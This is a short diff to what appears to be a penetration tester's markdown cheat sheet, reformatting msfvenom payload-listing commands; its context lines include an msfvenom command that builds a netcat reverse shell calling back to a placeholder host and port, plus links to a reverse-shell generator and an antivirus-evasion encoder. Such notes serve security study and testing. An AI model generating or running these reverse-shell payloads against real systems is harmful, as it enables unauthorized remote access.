@@ -17,8 +17,11 @@ https://www.revshells.com/
 `msfvenom -p cmd/unix/reverse_netcat lhost=LOCALIP lport=8888 R`
 
 ### List payloads
-`msfvenom --list payloads`
-`msfvenom -l | grep windows`
+```
+msfvenom --list payloads
+msfvenom -l | grep windows
+msfvenom --list | grep powershell
+```
 
 # Shikata Ga Nai, encoder for x86
 https://security.stackexchange.com/questions/130256/what-is-shikata-ga-nai
